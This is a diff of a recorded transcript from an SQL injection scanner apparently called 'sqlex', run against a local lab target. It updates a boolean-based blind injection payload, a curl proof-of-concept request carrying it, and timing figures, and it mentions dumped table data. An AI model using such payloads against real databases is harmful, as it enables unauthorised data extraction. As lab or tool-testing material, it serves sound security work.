@@ -5,10 +5,10 @@ $ sqlex -u 'http://127.0.0.1:8000/mysql/product?id=1' -t B -b --flush-session --
   Backend  : MySQL
   Technique: boolean-based blind
   Title    : AND boolean-based blind - WHERE or HAVING clause
-  Payload  :  AND 03756=3756
+  Payload  :  AND 08862=8862
   Evidence : true/false pair differentiated by Content Length, Page Ratio; 5 independent arithmetic conditions reproduced the split
 
-[POC] curl -sS -k -i 'http://127.0.0.1:8000/mysql/product?id=1%20AND%2003756%3D3756'
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/mysql/product?id=1%20AND%2008862%3D8862'
 
 [INFO] finding appended to /mnt/Data/0x00-{OnGoingJobs}/0x000 {Jobs}/0x01-{ Freelancing }/0x009 { hacking tools }/sqlex/lab-writeup/transcripts/LAB-01-findings.jsonl
 [INFO] markdown report written to /mnt/Data/0x00-{OnGoingJobs}/0x000 {Jobs}/0x01-{ Freelancing }/0x009 { hacking tools }/sqlex/lab-writeup/transcripts/LAB-01-report.md
@@ -46,6 +46,6 @@ $ sqlex -u 'http://127.0.0.1:8000/mysql/product?id=1' -t B -b --flush-session --
 +-------------------+----+-------------------+-------+---------------+
 [INFO] data saved to CSV under session directory
 
-[STATS] 2485 requests in 11.6s
+[STATS] 2485 requests in 12.2s
 
-[exit=0] [wall=11.6s]
+[exit=0] [wall=12.2s]
